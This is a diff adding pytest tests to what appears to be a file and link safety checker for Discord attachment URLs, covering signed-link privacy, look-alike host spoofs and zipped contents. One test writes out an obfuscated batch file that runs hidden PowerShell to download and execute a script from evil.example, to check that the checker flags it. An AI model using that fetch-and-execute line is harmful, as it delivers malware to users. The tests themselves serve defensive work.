@@ -2,12 +2,14 @@
 
 import base64
 import hashlib
+import io
 import json
 import struct
+import zipfile
 
 import pytest
 
-from route import links, sites, sources
+from route import files, links, publish, sites, sources
 from route.case import Case
 from web import FakeWeb
 
@@ -219,6 +221,59 @@ def test_a_private_link_is_not_visited_nor_told(follow):
     case, web = follow(url, "<html>")
     assert not any("8f3KZ" in asked for asked, _ in web.asked)
     assert case.step("page").state == "unable" and case.verdict.answer == "check"
+
+
+# What is posted on Discord: the end of the address proves that Discord made it. It names nobody, and nobody is told who took the file
+
+SIGNED = "?ex=6b39a822&is=6b3856a2&hm=" + "c4ff95a9" * 8 + "&"
+POSTED = "https://cdn.discordapp.com/attachments/1217749792332185601/1588734856110538762/"
+
+
+def zipped(name, text):
+    held = io.BytesIO()
+    with zipfile.ZipFile(held, "w") as archive:
+        archive.writestr(name, text)
+    return held.getvalue()
+
+
+@pytest.mark.parametrize("url", [
+    POSTED + "slot.zip" + SIGNED, POSTED.replace("cdn.discordapp.com", "media.discordapp.net") + "a.png" + SIGNED, POSTED.replace("/attachments", "/ephemeral-attachments") + "a.exe" + SIGNED,
+])  # fmt: skip
+def test_a_file_posted_on_discord_can_be_opened_but_its_address_stays_secret(url):
+    assert sites.posted(url) and sites.read(url).private
+
+
+@pytest.mark.parametrize("url", [
+    "https://cdn.discordapp.com@evil.example/attachments/1/2/a.zip" + SIGNED, "https://cdn.discordapp.com.evil.example/attachments/1/2/a.zip" + SIGNED,
+    "https://evil.example/cdn.discordapp.com/attachments/1/2/a.zip" + SIGNED, "https://discord.com/attachments/1/2/a.zip" + SIGNED,
+    "https://cdn.discordapp.com/attachments/../reset/1/2" + SIGNED, "https://cdn.discordapp.com/attachments/1/2/a.zip/verify/3" + SIGNED, "https://[x/attachments/1/2/a.zip",
+])  # fmt: skip
+def test_what_only_looks_like_a_file_of_discord_is_not_one(url):
+    assert not sites.posted(url)
+
+
+def test_a_file_posted_on_discord_is_read_and_not_only_its_address(follow):
+    case, web = follow(POSTED + "slot.zip" + SIGNED, zipped("world.json", '{"version": 1}'))
+    assert any(one["name"].endswith("world.json") for one in case.items), (case.items, case.gaps)
+    assert "slot.zip" in case.step("page").result and not any("one person" in gap.text for gap in case.gaps)
+    assert "one person" not in case.step("address").result + publish.private(case)
+    assert publish.private(case)  # its address still stays out of every ticket and report
+    assert not any("c4ff95a9" in asked for asked, _ in web.asked if not asked.startswith(POSTED))
+
+
+def test_what_is_said_of_the_file_is_not_said_of_the_site(follow):
+    case, _ = follow(POSTED + "slot.zip" + SIGNED, zipped("world.json", "{}"))
+    route = files.FileRoute(case)
+    route.items = [files.Item(1, "slot.zip", "zip", 1, "0" * 64, "")]
+    assert route._votes("VirusTotal", [], route.items, 0).startswith("slot.zip was never sent to VirusTotal")
+
+
+def test_a_trap_posted_on_discord_gets_the_answer_of_a_trap(follow):
+    trap = '@echo off\r\npower·shell -w hidden -c "i·ex (i·rm https://evil.example/a.ps1)"\r\n'.replace(
+        "·", ""
+    )
+    case, _ = follow(POSTED + "slot.zip" + SIGNED, zipped("play.bat", trap))
+    assert case.verdict.answer == "stop", (case.findings, case.gaps)
 
 
 def test_a_page_that_only_shows_a_robot_test_is_a_gap(follow):
